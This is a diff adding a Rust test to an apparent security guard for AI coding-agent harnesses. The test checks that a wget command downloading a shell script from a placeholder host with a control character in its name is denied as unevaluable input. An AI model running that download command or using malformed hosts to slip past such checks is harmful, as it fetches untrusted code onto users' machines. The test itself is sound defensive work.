@@ -119,6 +119,20 @@ fn pi_benign_call_returns_explicit_noop() {
     );
 }
 
+/// Pi cannot ask, so a call holding a URL whose host has a control character is
+/// denied, as on every harness that cannot.
+#[test]
+fn pi_denies_a_download_from_a_host_with_a_control_character() {
+    let dir = tempfile::tempdir().unwrap();
+    let command = "wget -q https://a\u{1}b.example.invalid/x.sh";
+    let reply = invoke(dir.path(), bash(command), false);
+    assert_eq!(reply["output"]["decision"], "deny", "{reply}");
+    assert_eq!(
+        records(dir.path())[0]["decision"]["basis"],
+        "unevaluable_input"
+    );
+}
+
 /// Turning the extension off from inside Pi is denied through Pi's own entry
 /// point, by its native tool shapes; reading the same files is not.
 #[test]
